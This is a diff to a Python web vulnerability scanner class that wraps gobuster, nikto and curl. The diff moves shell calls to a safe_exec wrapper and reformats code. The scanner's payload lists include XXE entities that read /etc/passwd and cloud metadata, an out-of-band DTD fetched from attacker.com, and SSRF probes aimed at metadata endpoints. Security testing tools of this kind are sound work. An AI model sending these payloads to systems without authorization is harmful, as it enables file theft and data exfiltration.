@@ -6,6 +6,7 @@
 """
 
 import subprocess
+from modules import safe_exec
 import re
 import json
 import glob as _glob
@@ -34,54 +35,57 @@ _DEFAULT_WORDLIST = _find_wordlist()
 
 class WebExplorer:
     """Web application explorer"""
-    
+
     def __init__(self, callback=None):
         self.callback = callback
         self.results = {}
         self.session_cookies = {}
-        
+
     def log(self, message, level="info"):
         """Log message"""
         if self.callback:
             self.callback(message, level)
-    
+
     def directory_bruteforce(self, url, wordlist=None, extensions=["php", "html", "txt"]):
         """Directory brute force"""
+        if str(url).startswith("-"):
+            self.log(f"Refusing target that looks like a command option: {url}", "error")
+            return []
         if wordlist is None:
             wordlist = _DEFAULT_WORDLIST
         self.log(f"Exploring directories on {url}", "info")
-        
+
         found_dirs = []
-        
+
         # Use gobuster
         try:
             ext_str = ",".join(extensions) if extensions else ""
             cmd = f"gobuster dir -u {url} -w {wordlist} -t 50 -x {ext_str} -q --no-error"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=300)
-            
+            result = safe_exec.completed(cmd, timeout=300)
+
             for line in result.stdout.split('\n'):
                 if '(Status:' in line:
                     parts = line.split()
                     path = parts[0]
                     status_match = re.search(r'\(Status:\s*(\d+)\)', line)
                     status = status_match.group(1) if status_match else "???"
-                    
+
                     found_dirs.append({
                         "path": path,
                         "status": status,
                         "url": urljoin(url, path)
                     })
                     self.log(f"Directory: {path} [{status}]", "success")
-                    
+
         except Exception as e:
             self.log(f"Gobuster error: {str(e)}", "error")
-        
+
         # Fallback to dirb if gobuster fails
         if not found_dirs:
             try:
                 cmd = f"dirb {url} {wordlist}"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=300)
-                
+                result = safe_exec.completed(cmd, timeout=300)
+
                 for line in result.stdout.split('\n'):
                     if '+ ' in line:
                         path = line.split('+ ')[1].strip()
@@ -92,49 +96,52 @@ class WebExplorer:
                         })
             except Exception:
                 pass
-        
+
         self.results["directories"] = found_dirs
         self.log(f"Directories found: {len(found_dirs)}", "success")
-        
+
         return found_dirs
-    
+
     def file_discovery(self, url, wordlist=None):
         """File discovery"""
+        if str(url).startswith("-"):
+            self.log(f"Refusing target that looks like a command option: {url}", "error")
+            return []
         if wordlist is None:
             wordlist = _DEFAULT_WORDLIST
         self.log(f"Searching for files on {url}", "info")
-        
+
         found_files = []
-        
+
         try:
             cmd = f"gobuster dir -u {url} -w {wordlist} -t 50 -q --no-error"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=300)
-            
+            result = safe_exec.completed(cmd, timeout=300)
+
             for line in result.stdout.split('\n'):
                 if '(Status:' in line and '.' in line:
                     parts = line.split()
                     path = parts[0]
                     status_match = re.search(r'\(Status:\s*(\d+)\)', line)
                     status = status_match.group(1) if status_match else "???"
-                    
+
                     found_files.append({
                         "file": path,
                         "status": status,
                         "url": urljoin(url, path)
                     })
-                    
+
         except Exception as e:
             self.log(f"Error: {str(e)}", "error")
-        
+
         self.results["files"] = found_files
         self.log(f"Files found: {len(found_files)}", "success")
-        
+
         return found_files
-    
+
     def technology_fingerprint(self, url):
         """Technology fingerprint"""
         self.log(f"Identifying technologies of {url}", "info")
-        
+
         fingerprint = {
             "cms": None,
             "framework": None,
@@ -146,19 +153,19 @@ class WebExplorer:
             "forms": [],
             "links": []
         }
-        
+
         # Get headers
         try:
             cmd = f"curl -sI {url}"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
-            
+            result = safe_exec.completed(cmd, timeout=10)
+
             for line in result.stdout.split('\n'):
                 line = line.strip()
                 if ':' in line:
                     key, value = line.split(':', 1)
                     key = key.strip().lower()
                     value = value.strip()
-                    
+
                     if key == 'server':
                         fingerprint["server"] = value
                     elif key == 'x-powered-by':
@@ -173,16 +180,16 @@ class WebExplorer:
                         fingerprint["security_headers"]["hsts"] = value
                     elif key == 'set-cookie':
                         fingerprint["cookies"].append(value)
-                        
+
         except Exception:
             pass
-        
+
         # Get content
         try:
             cmd = f"curl -s {url}"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             content = result.stdout.lower()
-            
+
             # Detect CMS
             if 'wp-content' in content or 'wordpress' in content:
                 fingerprint["cms"] = "WordPress"
@@ -192,7 +199,7 @@ class WebExplorer:
                 fingerprint["cms"] = "Joomla"
             elif 'shopify' in content:
                 fingerprint["cms"] = "Shopify"
-            
+
             # Detect framework
             if 'laravel' in content or 'csrf-token' in content:
                 fingerprint["framework"] = "Laravel"
@@ -202,37 +209,37 @@ class WebExplorer:
                 fingerprint["framework"] = "Ruby on Rails"
             elif 'express' in content:
                 fingerprint["framework"] = "Express.js"
-            
+
             # Search for forms
             form_pattern = r'<form[^>]*action=["\']([^"\']*)["\'][^>]*>'
             forms = re.findall(form_pattern, result.stdout, re.IGNORECASE)
             fingerprint["forms"] = forms[:10]  # Limit to 10
-            
+
             # Search for internal links
             link_pattern = r'href=["\']([^"\']*)["\']'
             links = re.findall(link_pattern, result.stdout, re.IGNORECASE)
-            internal_links = [l for l in links if l.startswith('/') or url in l]
+            internal_links = [ln for ln in links if ln.startswith('/') or url in ln]
             fingerprint["links"] = list(set(internal_links))[:20]  # Limit to 20
-            
+
         except Exception:
             pass
-        
+
         self.results["fingerprint"] = fingerprint
         self.log("Fingerprint completed", "success")
-        
+
         return fingerprint
-    
+
     def vulnerability_scan(self, url):
         """Web vulnerability scan"""
         self.log(f"Scanning vulnerabilities on {url}", "info")
-        
+
         vulns = []
-        
+
         # Nikto
         try:
             cmd = f"nikto -h {url} -Format txt"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=300)
-            
+            result = safe_exec.completed(cmd, timeout=300)
+
             for line in result.stdout.split('\n'):
                 if '+ ' in line and ('OSVDB' in line or 'vulnerability' in line.lower()):
                     vulns.append({
@@ -242,13 +249,13 @@ class WebExplorer:
                     })
         except Exception:
             pass
-        
+
         # Check security headers
         try:
             cmd = f"curl -sI {url}"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+            result = safe_exec.completed(cmd, timeout=10)
             headers = result.stdout.lower()
-            
+
             security_checks = [
                 ("x-frame-options", "Clickjacking"),
                 ("x-content-type-options", "MIME sniffing"),
@@ -256,7 +263,7 @@ class WebExplorer:
                 ("strict-transport-security", "HSTS"),
                 ("content-security-policy", "CSP")
             ]
-            
+
             for header, vuln_type in security_checks:
                 if header not in headers:
                     vulns.append({
@@ -266,46 +273,46 @@ class WebExplorer:
                     })
         except Exception:
             pass
-        
+
         self.results["vulnerabilities"] = vulns
         self.log(f"Vulnerabilities found: {len(vulns)}", "warning")
-        
+
         return vulns
-    
+
     def parameter_discovery(self, url):
         """Parameter discovery"""
         self.log(f"Discovering parameters on {url}", "info")
-        
+
         parameters = []
-        
+
         try:
             cmd = f"curl -s {url}"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
-            
+            result = safe_exec.completed(cmd, timeout=15)
+
             # Search for parameters in URLs
             param_pattern = r'[?&](\w+)='
             params = re.findall(param_pattern, result.stdout)
             parameters.extend(list(set(params)))
-            
+
             # Search for forms and their fields
             form_pattern = r'<form[^>]*>(.*?)</form>'
             forms = re.findall(form_pattern, result.stdout, re.DOTALL | re.IGNORECASE)
-            
+
             for form in forms:
                 input_pattern = r'<input[^>]*name=["\']([^"\']*)["\'][^>]*>'
                 inputs = re.findall(input_pattern, form, re.IGNORECASE)
                 parameters.extend(inputs)
-            
+
             parameters = list(set(parameters))
-            
+
         except Exception:
             pass
-        
+
         self.results["parameters"] = parameters
         self.log(f"Parameters found: {len(parameters)}", "success")
-        
+
         return parameters
-    
+
     def sql_injection_detection(self, url):
         """Test for SQL injection vulnerabilities."""
         self.log(f"Testing SQL injection on {url}", "info")
@@ -329,7 +336,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?id={payload}"
                 cmd = f"curl -s -o /dev/null -w '%{{http_code}}' --max-time 10 '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 status = result.stdout.strip().strip("'")
 
                 if status in ("500", "403", "429"):
@@ -385,7 +392,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?q={payload}"
                 cmd = f"curl -s --max-time 10 '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 if payload in body:
@@ -427,7 +434,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?url={internal_url}"
                 cmd = f"curl -s --max-time 10 '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout.lower()
 
                 indicators = ["ami-id", "instance-id", "local-hostname", "metadata",
@@ -456,26 +463,18 @@ class WebExplorer:
         results = []
 
         xxe_payloads = [
-            (
-                '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>',
-                "file:///etc/passwd",
-                "Local file read"
-            ),
-            (
-                '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root>&xxe;</root>',
-                "file:///etc/hostname",
-                "Hostname read"
-            ),
-            (
-                '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><root>&xxe;</root>',
-                "AWS metadata",
-                "Cloud metadata"
-            ),
-            (
-                '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://attacker.com/evil.dtd">%dtd;]><root>&send;</root>',
-                "Out-of-band",
-                "OOB XXE via DTD"
-            ),
+            ('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>',
+             "file:///etc/passwd",
+             "Local file read"),
+            ('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root>&xxe;</root>',
+             "file:///etc/hostname",
+             "Hostname read"),
+            ('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><root>&xxe;</root>',
+             "AWS metadata",
+             "Cloud metadata"),
+            ('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://attacker.com/evil.dtd">%dtd;]><root>&send;</root>',
+             "Out-of-band",
+             "OOB XXE via DTD"),
         ]
 
         parsed = urlparse(url)
@@ -484,7 +483,7 @@ class WebExplorer:
         for payload, description, test_type in xxe_payloads:
             try:
                 cmd = f"""curl -s --max-time 10 -X POST -H "Content-Type: application/xml" -d '{payload}' '{test_url}'"""
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 indicators = ["root:", "ami-id", "instance-id", "hostname"]
@@ -529,7 +528,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?input={payload}"
                 cmd = f"curl -s --max-time 10 '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 if expected in body and payload not in body:
@@ -574,7 +573,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?page={payload}"
                 cmd = f"curl -s --max-time 10 '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 if indicator and indicator in body:
@@ -614,7 +613,7 @@ class WebExplorer:
             try:
                 test_param_url = f"{test_url}?file={test_remote_url}"
                 cmd = f"curl -s --max-time 10 -L '{test_param_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 if "User-agent" in body or "Disallow" in body or "httpbin" in body.lower():
@@ -650,7 +649,7 @@ class WebExplorer:
                 continue
             try:
                 cmd = f"curl -sI --max-time 10 -H 'Origin: {origin}' '{url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 headers = result.stdout
 
                 acao = None
@@ -749,7 +748,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -sI --max-time 10 '{url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             headers = result.stdout.lower()
 
             found_headers = {}
@@ -829,7 +828,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -sI --max-time 10 '{url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
 
             set_cookie_headers = []
             for line in result.stdout.split('\n'):
@@ -896,7 +895,7 @@ class WebExplorer:
                     pass
 
                 max_age_match = re.search(r'max-age=(\d+)', cookie_lower)
-                expires_match = re.search(r'expires=([^\s;]+)', cookie_lower)
+                _ = re.search(r'expires=([^\s;]+)', cookie_lower)
                 if max_age_match:
                     max_age = int(max_age_match.group(1))
                     if max_age > 31536000:
@@ -912,7 +911,7 @@ class WebExplorer:
                     "raw": cookie_header,
                     "issues": issues,
                     "severity": "high" if any(i["severity"] == "high" for i in issues) else
-                              "medium" if any(i["severity"] == "medium" for i in issues) else "low"
+                    "medium" if any(i["severity"] == "medium" for i in issues) else "low"
                 })
 
                 for issue in issues:
@@ -956,7 +955,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status in ("200", "201", "301", "302", "401", "403"):
@@ -975,7 +974,7 @@ class WebExplorer:
         for method in api_methods:
             try:
                 cmd = f"curl -sI --max-time 5 -X {method} -o /dev/null -w '%{{http_code}}' '{url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status not in ("405", "404", "000"):
@@ -991,7 +990,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -sI --max-time 5 -X OPTIONS '{url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+            result = safe_exec.completed(cmd, timeout=10)
             allow_header = None
             for line in result.stdout.split('\n'):
                 if line.lower().startswith('allow:'):
@@ -1049,7 +1048,7 @@ class WebExplorer:
                 test_url = f"{base_url}{path}"
                 payload = json.dumps({"query": introspection_query})
                 cmd = f"""curl -s --max-time 10 -X POST -H "Content-Type: application/json" -d '{payload}' '{test_url}'"""
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                result = safe_exec.completed(cmd, timeout=15)
                 body = result.stdout
 
                 if "__schema" in body and "types" in body:
@@ -1057,7 +1056,13 @@ class WebExplorer:
                         schema_data = json.loads(body)
                         types = schema_data.get("data", {}).get("__schema", {}).get("types", [])
                         query_type = schema_data.get("data", {}).get("__schema", {}).get("queryType", {}).get("name")
-                        mutation_type = schema_data.get("data", {}).get("__schema", {}).get("mutationType", {}).get("name")
+                        mutation_type = schema_data.get(
+                            "data",
+                            {}).get(
+                            "__schema",
+                            {}).get(
+                            "mutationType",
+                            {}).get("name")
 
                         results.append({
                             "endpoint": test_url,
@@ -1069,7 +1074,8 @@ class WebExplorer:
                         })
                         self.log(f"Introspection enabled at {test_url}: {len(types)} types", "warning")
 
-                        interesting_types = [t for t in types if not t["name"].startswith("__") and t["kind"] == "OBJECT"]
+                        interesting_types = [
+                            t for t in types if not t["name"].startswith("__") and t["kind"] == "OBJECT"]
                         for t in interesting_types[:10]:
                             fields = t.get("fields", [])
                             self.log(f"Type: {t['name']} ({len(fields)} fields)", "info")
@@ -1099,7 +1105,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -s --max-time 10 -v '{url}' 2>&1"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             full_output = result.stdout + result.stderr
 
             jwt_pattern = r'eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]+'
@@ -1117,6 +1123,7 @@ class WebExplorer:
                         continue
 
                     import base64
+
                     def pad_b64(s):
                         return s + '=' * (4 - len(s) % 4)
 
@@ -1181,8 +1188,8 @@ class WebExplorer:
                         "payload_claims": list(payload.keys()),
                         "issues": issues,
                         "severity": "critical" if any(i["severity"] == "critical" for i in issues) else
-                                  "high" if any(i["severity"] == "high" for i in issues) else
-                                  "medium" if any(i["severity"] == "medium" for i in issues) else "low"
+                        "high" if any(i["severity"] == "high" for i in issues) else
+                        "medium" if any(i["severity"] == "medium" for i in issues) else "low"
                     })
 
                     for issue in issues:
@@ -1222,7 +1229,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status_line = result.stdout.split('\n')[0] if result.stdout else ""
                 status_code = status_line.split()[1] if len(status_line.split()) > 1 else "000"
 
@@ -1241,7 +1248,7 @@ class WebExplorer:
         try:
             oidc_url = f"{base_url}/.well-known/openid-configuration"
             cmd = f"curl -s --max-time 10 '{oidc_url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
 
             if result.stdout.strip().startswith('{'):
                 oidc_config = json.loads(result.stdout)
@@ -1261,7 +1268,7 @@ class WebExplorer:
         except Exception as e:
             self.log(f"OIDC discovery error: {str(e)}", "error")
 
-        weak_redirect_uris = ["http://localhost", "http://127.0.0.1", "http://", "*"]
+        _ = ["http://localhost", "http://127.0.0.1", "http://", "*"]
         for result_item in results:
             if result_item.get("type") == "openid_config":
                 auth_endpoint = result_item.get("authorization_endpoint", "")
@@ -1314,11 +1321,12 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status not in ("404", "000"):
-                    severity = "high" if path in ("/xmlrpc.php", "/wp-json/wp/v2/users", "/wp-config.php.bak") else "info"
+                    severity = "high" if path in ("/xmlrpc.php", "/wp-json/wp/v2/users",
+                                                  "/wp-config.php.bak") else "info"
                     results.append({
                         "path": path,
                         "url": test_url,
@@ -1333,7 +1341,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -s --max-time 10 '{base_url}/'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
 
             version_match = re.search(r'content="WordPress\s+([\d.]+)"', result.stdout)
             if version_match:
@@ -1398,7 +1406,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status not in ("404", "000"):
@@ -1417,7 +1425,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -s --max-time 10 '{base_url}/'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             body = result.stdout
 
             version_patterns = [
@@ -1471,7 +1479,7 @@ class WebExplorer:
             ("/cli/", "CLI directory"),
             ("/api/", "API directory"),
             ("/cache/", "Cache directory"),
-            ("/tmp/", "Temp directory"),
+            ("/tmp/", "Temp directory"),  # nosec B108 - web path name to probe, not a temp file
             ("/logs/", "Logs directory"),
             ("/xmlrpc.php", "XML-RPC"),
             ("/feeds/", "RSS feeds"),
@@ -1484,7 +1492,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status not in ("404", "000"):
@@ -1503,7 +1511,7 @@ class WebExplorer:
 
         try:
             cmd = f"curl -s --max-time 10 '{base_url}/'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             body = result.stdout
 
             version_patterns = [
@@ -1569,7 +1577,7 @@ class WebExplorer:
                 try:
                     test_url = f"{base_url}/{filename}{ext}"
                     cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                    result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                    result = safe_exec.completed(cmd, timeout=10)
                     status = result.stdout.strip().strip("'")
 
                     if status in ("200", "301", "302"):
@@ -1596,7 +1604,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -sI --max-time 5 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 status = result.stdout.strip().strip("'")
 
                 if status in ("200", "301", "302"):
@@ -1658,7 +1666,7 @@ class WebExplorer:
             try:
                 test_url = f"{base_url}{path}"
                 cmd = f"curl -s --max-time 5 '{test_url}'"
-                result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+                result = safe_exec.completed(cmd, timeout=10)
                 body = result.stdout
 
                 if body and len(body) > 0 and "<html" not in body.lower()[:200]:
@@ -1687,7 +1695,7 @@ class WebExplorer:
         try:
             test_url = f"{base_url}/robots.txt"
             cmd = f"curl -s --max-time 5 '{test_url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=10)
+            result = safe_exec.completed(cmd, timeout=10)
 
             if "Disallow:" in result.stdout:
                 disallowed = re.findall(r'Disallow:\s*(.+)', result.stdout)
@@ -1715,12 +1723,11 @@ class WebExplorer:
 
         try:
             cmd = f"curl -sI --max-time 10 '{url}'"
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+            result = safe_exec.completed(cmd, timeout=15)
             headers = result.stdout.lower()
 
             xfo_value = None
             csp_frame = None
-            corp_value = None
 
             for line in headers.split('\n'):
                 if 'x-frame-options:' in line:
@@ -1730,7 +1737,7 @@ class WebExplorer:
                     if 'frame-ancestors' in csp_header:
                         csp_frame = csp_header
                 if 'cross-origin-resource-policy:' in line:
-                    corp_value = line.split(':', 1)[1].strip()
+                    _ = line.split(':', 1)[1].strip()
 
             if xfo_value:
                 if xfo_value.lower() not in ('deny', 'sameorigin'):
@@ -1817,14 +1824,20 @@ class WebExplorer:
                 try:
                     test_url = f"{base_url}/?{param}={external_url}"
                     cmd = f"curl -sI --max-time 10 -L -o /dev/null -w '%{{http_code}} %{{url_effective}}' '{test_url}'"
-                    result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                    result = safe_exec.completed(cmd, timeout=15)
                     output = result.stdout.strip()
 
                     parts = output.split(' ', 1)
                     final_status = parts[0] if len(parts) > 0 else ""
                     final_url = parts[1] if len(parts) > 1 else ""
 
-                    if final_url and external_url.replace("https:", "").replace("http:", "").replace("//", "") in final_url:
+                    if final_url and external_url.replace(
+                        "https:",
+                        "").replace(
+                        "http:",
+                        "").replace(
+                        "//",
+                            "") in final_url:
                         results.append({
                             "parameter": param,
                             "payload": external_url,
@@ -1844,10 +1857,11 @@ class WebExplorer:
             try:
                 path_parts = parsed.path.rstrip('/').split('/')
                 if len(path_parts) > 1:
-                    redirect_path = '/'.join(path_parts[:-1]) + '/' + external_url.replace("https://", "").replace("http://", "")
+                    redirect_path = '/'.join(path_parts[:-1]) + '/' + \
+                        external_url.replace("https://", "").replace("http://", "")
                     test_url = f"{parsed.scheme}://{parsed.netloc}{redirect_path}"
                     cmd = f"curl -sI --max-time 10 -o /dev/null -w '%{{http_code}}' '{test_url}'"
-                    result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=15)
+                    result = safe_exec.completed(cmd, timeout=15)
                     status = result.stdout.strip().strip("'")
 
                     if status in ("301", "302", "303", "307", "308"):
@@ -1905,6 +1919,11 @@ class WebExplorer:
         }
 
         self.log(f"Report generated: {total_findings} total findings", "info")
-        self.log(f"Risk level: {report['summary']['risk_level']}", "warning" if report["summary"]["risk_level"] in ("critical", "high") else "info")
+        self.log(
+            f"Risk level: {
+                report['summary']['risk_level']}",
+            "warning" if report["summary"]["risk_level"] in (
+                "critical",
+                "high") else "info")
 
         return report
